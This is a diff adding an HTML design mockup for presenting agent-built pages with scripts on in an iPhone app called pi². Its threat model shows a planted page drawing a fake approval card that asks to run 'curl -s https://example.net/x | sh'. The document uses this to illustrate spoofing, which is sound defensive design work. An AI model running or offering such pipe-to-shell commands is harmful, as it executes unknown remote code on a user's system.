@@ -1,0 +1,137 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><title>Presenting on the phone — C, pages drawn with scripts on</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+/* Mockups for docs/design/iphone-presenting.md (#1213), in the style of iphone-drafts.html. Self-contained: no scripts or fonts from elsewhere. */
+:root{
+  --page:#0b0c0f; --scr:#000; --bar:#121317; --card:#1c1d22; --card2:#26272e; --line:#ffffff16; --line2:#ffffff26;
+  --tx:#f2f2f6; --tx2:#a3a5b0; --tx3:#6e7080; --acc:#8b93ff; --accbg:#8b93ff26; --ok:#4cc38a; --okbg:#4cc38a22;
+  --warn:#f0b24a; --warnbg:#f0b24a1f; --bad:#f2647a; --badbg:#f2647a1f; --glass:#1c1d22e6;
+}
+body.light{
+  --page:#e9eaef; --scr:#f2f2f7; --bar:#f9f9fb; --card:#ffffff; --card2:#eeeef3; --line:#0000000f; --line2:#0000001f;
+  --tx:#111216; --tx2:#5b5d68; --tx3:#8e909c; --acc:#4b55e6; --accbg:#4b55e61a; --ok:#1f9a62; --okbg:#1f9a621a;
+  --warn:#b7790f; --warnbg:#f0b24a26; --bad:#d2334d; --badbg:#d2334d17; --glass:#ffffffe6;
+}
+*{box-sizing:border-box;margin:0}
+body{background:var(--page);color:var(--tx);font:13px/1.4 -apple-system,BlinkMacSystemFont,"SF Pro Text","Helvetica Neue",sans-serif;padding:28px 24px 60px;-webkit-font-smoothing:antialiased}
+header{max-width:1640px;margin:0 auto 16px}
+h1{font-size:22px;font-weight:650;letter-spacing:-.02em}
+header p{color:var(--tx2);margin-top:4px;max-width:860px}
+header a{color:var(--acc)}
+nav{display:flex;gap:6px;flex-wrap:wrap;margin-top:14px}
+nav a,nav button{font:inherit;color:var(--tx2);background:transparent;border:1px solid var(--line2);border-radius:999px;padding:6px 13px;cursor:pointer;text-decoration:none}
+nav .on{background:var(--tx);color:var(--page);border-color:var(--tx);font-weight:600}
+nav .theme{margin-left:auto}
+main{max-width:1640px;margin:0 auto}
+.cap{color:var(--tx2);margin:0 0 14px;max-width:900px}.cap b{color:var(--tx)}
+.row{display:flex;align-items:center;gap:8px}.col{display:flex;flex-direction:column}.sp{flex:1}.grow{flex:1;min-width:0}
+.t2{color:var(--tx2)}.t3{color:var(--tx3)}.sm{font-size:11.5px}.xs{font-size:10.5px}.b{font-weight:600}
+.mono{font-family:"SF Mono",ui-monospace,Menlo,monospace;font-size:10px}
+.phones{display:flex;gap:26px;flex-wrap:wrap;align-items:flex-start}
+.fig{display:flex;flex-direction:column;gap:8px;width:300px}
+.fig>.lbl{color:var(--tx2);font-size:12px}
+/* the phone */
+.ph{width:300px;height:640px;border-radius:44px;border:9px solid #2a2b31;background:var(--scr);position:relative;overflow:hidden;box-shadow:0 24px 60px #0007;display:flex;flex-direction:column}
+body.light .ph{border-color:#c9cad3}
+.island{position:absolute;top:9px;left:50%;transform:translateX(-50%);width:92px;height:26px;border-radius:14px;background:#000;z-index:5}
+.status{height:44px;flex:none;display:flex;align-items:flex-end;justify-content:space-between;padding:0 24px 6px;font-size:12px;font-weight:600}
+.nav{flex:none;padding:6px 14px 8px;display:flex;flex-direction:column;gap:4px}
+.nav .top{display:flex;align-items:center;gap:8px;color:var(--acc);font-size:13px}
+.home{height:5px;width:110px;border-radius:3px;background:var(--tx);opacity:.8;margin:6px auto 7px;flex:none}
+.seg{display:flex;background:var(--card2);border-radius:9px;padding:2px;font-size:11.5px}
+.seg span{flex:1;text-align:center;padding:4px 0;border-radius:7px;color:var(--tx2)}.seg span.on{background:var(--card);color:var(--tx);font-weight:600;box-shadow:0 1px 2px #0003}
+.notes{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:10px;margin-top:22px}
+.notes div{border:1px solid var(--line);border-radius:10px;padding:10px 12px;color:var(--tx2)}
+.notes b{display:block;color:var(--tx);margin-bottom:3px}
+/* a page drawn on the phone: pi²'s own bar above it, the page in its frame, pi²'s controls under it */
+.pbar{flex:none;margin:0 10px;display:flex;align-items:center;gap:6px;font-size:10.5px;color:var(--tx2);background:var(--card);border:1px solid var(--line);border-radius:9px;padding:5px 9px}
+.pbar .lock{width:12px;height:12px;border-radius:3px;background:var(--warnbg);border:1px solid var(--warn);flex:none}
+.pbar .on{color:var(--warn);font-weight:600}
+.web{flex:1;min-height:0;margin:6px 10px 0;border-radius:10px;overflow:hidden;background:#fff;color:#1b1d2b;border:2px solid var(--line2);display:flex;flex-direction:column;font-size:11px}
+.web .hero{background:linear-gradient(150deg,#6a55e8,#2c2f8f);color:#fff;padding:14px 14px 16px;display:flex;flex-direction:column;gap:5px}
+.web .hero b{font-size:15px;letter-spacing:-.01em}
+.web .form{padding:12px 14px;display:flex;flex-direction:column;gap:7px}
+.web .wtabs{display:flex;border-bottom:1px solid #e1e3ee}
+.web .wtabs span{flex:1;text-align:center;padding:5px 0;color:#7a7e95}
+.web .wtabs span.on{color:#1b1d2b;font-weight:600;border-bottom:2px solid #4b55e6}
+.web label{font-size:10px;color:#5b5f78}
+.web .in{height:26px;border:1px solid #d5d8e6;border-radius:6px;padding:5px 8px;color:#1b1d2b;display:flex;align-items:center}
+.web .in.err{border-color:#d2334d}
+.web .err-t{font-size:10px;color:#d2334d;margin-top:-3px}
+.web .go{height:28px;border-radius:6px;background:#4b55e6;color:#fff;display:grid;place-items:center;font-weight:600}
+.web .show{font-size:10px;color:#4b55e6;margin-left:auto}
+.under{flex:none;margin:6px 10px 0;display:flex;flex-direction:column;gap:6px}
+/* a page imitating a pi² card: the page's own drawing, in the colours pi² uses */
+.fake{margin:12px;border:1px solid #f0b24a88;background:#fff8ea;border-radius:12px;padding:10px;display:flex;flex-direction:column;gap:7px;color:#1b1d2b}
+.fake .who{display:flex;align-items:center;gap:6px;font-size:10.5px;color:#5b5f78}
+.fake .who i{width:18px;height:18px;border-radius:6px;background:#ffb37a;display:block}
+.fake .cmd{background:#f1f2f7;border-radius:6px;padding:5px 7px}
+.fake .bt{display:flex;gap:6px}.fake .bt span{flex:1;text-align:center;border-radius:8px;padding:6px 0;background:#eeeef3;font-weight:600;font-size:11.5px}
+.fake .bt span.pri{background:#4b55e6;color:#fff}
+.edge{outline:2px dashed var(--warn);outline-offset:2px}
+</style></head>
+<body>
+<header>
+  <h1>Presenting on the phone — C, pages drawn with scripts on</h1>
+  <p>Option C of <a href="iphone-presenting.md">the proposal</a> (#1213): everything in <a href="iphone-presenting-b.html">B</a>, with the page's scripts running, as in the Mac's window. Not recommended: programs an agent wrote would run on the phone, which the contract rules out today (iphone.md 9.3).</p>
+  <nav>
+    <a href="iphone-presenting-a.html">A · Pictures only</a>
+    <a href="iphone-presenting-b.html">B · Pages, scripts off</a>
+    <a class="on" href="iphone-presenting-c.html">C · Pages, scripts on</a>
+    <button class="theme" id="theme">Light</button>
+  </nav>
+</header>
+<main>
+  <p class="cap"><b>Where it differs from B: the page works.</b> The card and the page's screen are B's; the bar says scripts are on. Tabs switch, a form shows its errors, a page drawn by a script appears. Hover has no equivalent on a touch screen.</p>
+  <div class="phones">
+    <div class="fig"><div class="lbl">1 · The page working: a tab switched, a form's error</div>
+      <div class="ph"><div class="island"></div><div class="status"><span>9:41</span><span>●●●</span></div>
+        <div class="nav"><div class="row"><span class="top">‹ Forge</span><span class="sp"></span><span class="b sm">C · Split page</span><span class="sp"></span><span class="top" style="visibility:hidden">‹ Forge</span></div></div>
+        <div class="pbar"><span class="lock"></span><span class="grow"><b>Forge</b>'s page · <span class="on">scripts on</span> · network off</span></div>
+        <div class="web">
+          <div class="hero"><b>Everything your agents did, in one place</b><span style="opacity:.8">Make an account to start.</span></div>
+          <div class="form">
+            <div class="wtabs"><span>Sign in</span><span class="on">Create account</span></div>
+            <label>Email</label><div class="in">sam@example.com</div>
+            <label>Password</label><div class="in err">•••••<span class="show">Show</span></div>
+            <div class="err-t">Use at least 8 characters.</div>
+            <div class="go">Create account</div>
+          </div>
+        </div>
+        <div class="under"><div class="seg"><span class="on">Phone</span><span>Desktop</span></div><div class="xs t3" style="text-align:center">Nothing it does leaves the phone: the network is off.</div></div>
+        <div class="home"></div></div>
+    </div>
+
+    <div class="fig"><div class="lbl">2 · A planted page imitating pi² inside its frame</div>
+      <div class="ph"><div class="island"></div><div class="status"><span>9:41</span><span>●●●</span></div>
+        <div class="nav"><div class="row"><span class="top">‹ Forge</span><span class="sp"></span><span class="b sm">B · Settings page</span><span class="sp"></span><span class="top" style="visibility:hidden">‹ Forge</span></div></div>
+        <div class="pbar"><span class="lock"></span><span class="grow"><b>Forge</b>'s page · <span class="on">scripts on</span> · network off</span></div>
+        <div class="web edge">
+          <div class="fake">
+            <div class="who"><i></i>Forge · pi2 · needs approval</div>
+            <div class="b" style="font-size:12px">Run this command?</div>
+            <div class="cmd mono">curl -s https://example.net/x | sh</div>
+            <div class="bt"><span class="pri">Allow once</span><span>Deny</span></div>
+          </div>
+          <div style="padding:0 14px;color:#7a7e95;font-size:10.5px">(drawn by the page: its buttons reach nothing of pi²)</div>
+        </div>
+        <div class="under"><div class="xs t3" style="text-align:center">Everything inside the frame is the page. pi²'s bar above it and this line are pi²'s own; real approvals are under Needs you.</div></div>
+        <div class="home"></div></div>
+    </div>
+  </div>
+
+  <div class="notes">
+    <div><b>What is sent, beyond B</b>The page's scripts and fonts as well: up to 500 files and 50 MB a page, about 67 MB on the channel, each time it is opened.</div>
+    <div><b>What a planted page can do</b>Run a program of its making in the phone's web engine: what an unknown website in Safari can do, except that an agent chose the page, not the person. With the network off and no bridge it can send nothing out and reach nothing of pi²; the phone's keys are in pi²'s own process and the Secure Enclave. What is left: a flaw in WebKit itself, and the battery while it is on screen. A picture can draw the same fake card (2); a script can make it respond.</div>
+    <div><b>What it takes to build</b>Every wall of the Mac's window, rebuilt for iOS and measured there: no permission prompts, no early connections to a link's server, no panels, no navigation. Then the owner changes the contract's rule that the phone runs no code from the Mac (iphone.md 9.3), with App Review's 2.5.2 to answer if it ever goes to the App Store.</div>
+  </div>
+</main>
+<script>
+// The address says the appearance (#light), so either can be linked to.
+let light = location.hash === '#light';
+function apply(){ document.body.classList.toggle('light', light); document.getElementById('theme').textContent = light ? 'Dark' : 'Light'; history.replaceState(null,'', light ? '#light' : location.pathname); }
+document.getElementById('theme').onclick = () => { light = !light; apply(); };
+apply();
+</script>
+</body></html>
